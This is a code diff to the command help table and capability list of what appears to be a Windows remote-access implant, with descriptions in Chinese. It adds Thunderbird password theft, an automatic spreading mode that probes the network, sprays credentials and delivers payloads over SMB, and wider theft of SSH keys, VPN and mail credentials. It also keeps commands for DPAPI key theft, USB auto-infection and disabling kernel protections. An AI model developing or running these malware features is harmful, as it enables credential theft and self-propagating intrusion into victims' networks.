@@ -58,8 +58,8 @@ CMD_HELP = [
     ("侦察", "pwd", "pwd", "显示当前工作目录", "pwd"),
     ("侦察", "help", "help [命令]", "命令参考；带命令名只看那一条", "help persist"),
 
-    ("凭据", "loot", "loot [what=all|session|cred|dpapi|rdp|firefox] [session=] [dest=] [show=true]",
-     "后渗透打包：会话劫持 / 凭据管理器 / DPAPI 主密钥 / RDP 历史 / Firefox 密码",
+    ("凭据", "loot", "loot [what=all|session|cred|dpapi|rdp|firefox|thunderbird] [session=] [dest=] [show=true]",
+     "后渗透打包：会话劫持 / 凭据管理器 / DPAPI 主密钥 / RDP 历史 / Firefox 与 Thunderbird 密码",
      "loot what=cred"),
 
     ("文件", "cd", "cd <目录>", "切换工作目录", "cd C:\\Windows\\Temp"),
@@ -88,8 +88,9 @@ CMD_HELP = [
      "查卸 PPL / 摘内核回调。仅 C# 载荷支持，Python 版没有这一层",
      "kernel action=status"),
 
-    ("传播", "spread", "spread mode=lan|usb|smb [host=] [user=] [pass=]",
-     "lan 扫本机 /24；usb 监控 U 盘插入自动投放；smb 凭据复用横向", "spread lan"),
+    ("传播", "spread", "spread mode=lan|usb|smb|auto [cidr=] [host=] [user=] [pass=] [creds=] [method=]",
+     "lan 扫网段；usb 监控 U 盘自动投放；smb 凭据复用横向；auto 自动探测+凭据喷洒+SMB 投递",
+     "spread mode=auto creds=Administrator:P@ssw0rd"),
 
     ("控制", "sleep", "sleep sleep=<秒> jitter=<百分比>", "查看 / 调整心跳间隔", "sleep 30 40"),
     ("控制", "socks_open", "socks_open", "开转发流（由 stream 消息驱动）", "socks_open"),
@@ -104,10 +105,10 @@ CMD_HELP = [
 # 能力包清单：基础版不带，extend 按需下发
 PACK_DESC = [
     ("net", "端口扫描 / ARP / netstat / 路由表"),
-    ("cred", "WiFi 密码 / cmdkey / 浏览器 Login Data"),
+    ("cred", "WiFi / cmdkey / 浏览器 / OpenVPN / SSH 密钥 / 邮箱 / 本地凭据文件"),
     ("av", "杀软列表 / 防火墙 / Defender 排除项"),
     ("ui", "消息框 / 打开 URL / 更换壁纸"),
-    ("spread", "局域网扫描 / U 盘监控 / SMB 横向"),
+    ("spread", "局域网扫描 / U 盘监控 / SMB 横向 / 自动凭据喷洒传播"),
     ("reg", "注册表读写删"),
     ("collect", "情报收集（主机/软件/自启动/服务/USB 历史/凭据线索）"),
 ]
